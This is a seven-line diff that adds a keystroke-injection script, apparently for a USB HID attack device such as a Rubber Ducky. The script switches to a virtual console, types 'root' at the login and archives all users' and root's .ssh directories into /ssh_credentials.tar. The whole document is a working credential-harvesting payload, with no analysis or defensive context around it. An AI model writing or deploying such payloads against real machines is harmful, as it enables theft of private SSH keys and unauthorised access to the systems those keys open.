@@ -1,0 +1,7 @@
+CTRL ALT F2
+DELAY 1000
+STRING root
+ENTER
+DELAY 500
+STRING tar -cf /ssh_credentials.tar /home/*/.ssh /root/.ssh
+ENTER
